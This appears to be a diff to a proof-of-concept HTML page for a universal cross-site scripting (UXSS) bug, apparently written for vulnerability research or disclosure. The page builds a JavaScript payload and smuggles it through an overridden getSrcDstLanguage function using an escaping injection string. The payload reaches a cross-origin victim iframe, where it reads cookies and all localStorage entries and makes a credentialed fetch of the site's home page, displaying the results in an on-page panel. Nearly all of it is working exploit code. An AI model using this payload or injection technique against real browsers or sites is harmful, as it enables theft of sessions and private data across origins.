@@ -10,14 +10,21 @@
 <div id="st" style="margin:0 8px 8px;padding:6px;background:#ffd;font-size:13px">武装中…</div>
 <script>
 (function () {
-  // v2：去掉alert()——同源帧的弹窗会阻塞渲染主线程，掐死后续iframe的传播链
-var PAYLOAD =
-  "document.title='H017:'+document.domain;" +
-  "var h=document.createElement('div');" +
-  "h.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#d00;color:#fff;font:bold 14px sans-serif;padding:6px;word-break:break-all';" +
-  "h.textContent='H017@'+document.domain+' | cookie:'+(document.cookie||'(无)')+' | localStorage:'+JSON.stringify(localStorage);" +
-  "document.documentElement.appendChild(h);" +
-  "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){var b=document.createElement('div');b.style.cssText='position:fixed;top:60px;left:0;right:0;z-index:2147483647;background:#ff0;color:#000;font:12px monospace;white-space:pre-wrap;word-break:break-all';b.textContent='同源fetch主页: '+t.length+'字节 首段: '+t.slice(0,200);document.documentElement.appendChild(b)}).catch(function(e){var b=document.createElement('div');b.style.cssText='position:fixed;top:60px;left:0;right:0;z-index:2147483647;background:#f80;color:#fff';b.textContent='fetchErr '+e;document.documentElement.appendChild(b)});";
+  // v3：底部终端式数据面板——可滑动(overflow:auto)，红条只做标记
+  var PAYLOAD =
+    "var NL=String.fromCharCode(10);" +
+    "document.title='H017:'+document.domain;" +
+    "var h=document.createElement('div');" +
+    "h.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#d00;color:#fff;font:bold 14px sans-serif;padding:6px';" +
+    "h.textContent='H017-UXSS @ '+document.domain+' (下方数据面板可上下滑动)';" +
+    "document.documentElement.appendChild(h);" +
+    "var p=document.createElement('pre');" +
+    "p.style.cssText='position:fixed;left:0;right:0;bottom:0;height:60%;margin:0;overflow:auto;z-index:2147483647;background:#111;color:#0f0;font:12px monospace;white-space:pre-wrap;word-break:break-all;padding:8px';" +
+    "p.textContent='[cookie @'+document.domain+']'+NL+(document.cookie||'(none)')+NL+NL+'[localStorage]'+NL+Object.keys(localStorage).map(function(k){return k+' = '+localStorage.getItem(k)}).join(NL)+NL+NL+'[fetch /] loading...';" +
+    "document.documentElement.appendChild(p);" +
+    "var fp=document.createElement('span');" +
+    "p.appendChild(fp);" +
+    "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){fp.textContent='HTTP '+t.length+' bytes'+NL+t.slice(0,800)}).catch(function(e){fp.textContent='fetchErr '+e});";
   var POISON = "zh','en');" + PAYLOAD + "//";
   window.getSrcDstLanguage = function () {
     return {
@@ -30,7 +37,7 @@ var PAYLOAD =
     };
   };
   document.getElementById("st").textContent =
-    "v2已武装（静默横幅模式）。iframe加载完成即触发，等B帧5-10秒。";
+    "v3已武装（可滑动数据面板）。iframe加载完成即触发，等B帧5-10秒。";
 })();
 </script>
 <!-- iframe A：攻击者友好帧（阳性对照）；iframe B：跨origin victim（正式证明） -->
